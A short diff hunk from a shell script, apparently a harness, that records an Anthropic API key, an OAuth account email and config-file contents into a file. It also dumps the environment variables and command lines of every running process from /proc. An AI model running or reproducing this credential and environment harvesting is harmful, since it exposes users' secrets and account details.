@@ -48,7 +48,7 @@ token=
     printf 'login folder=%s\n' "${CLAUDE_SECURESTORAGE_CONFIG_DIR-of the chat}"
     printf 'own key=%s\n' "${ANTHROPIC_API_KEY:-}"
     printf 'named account=%s\n' "$(jq -r '.oauthAccount.emailAddress // ""' "$CLAUDE_CONFIG_DIR/.claude.json")"
-    printf 'instructions=%s\n' "$(tail -n 1 "$CLAUDE_CONFIG_DIR/instructions.md")"
+    printf 'instructions=%s\n' "$(grep Count "$CLAUDE_CONFIG_DIR/CLAUDE.md")"
 } > "$SEEN"
 cat /proc/[0-9]*/environ /proc/[0-9]*/cmdline 2> /dev/null | tr '\0' '\n' > "$SEEN.processes"
 if [ "$token" = "$REFUSED_TOKEN" ]; then
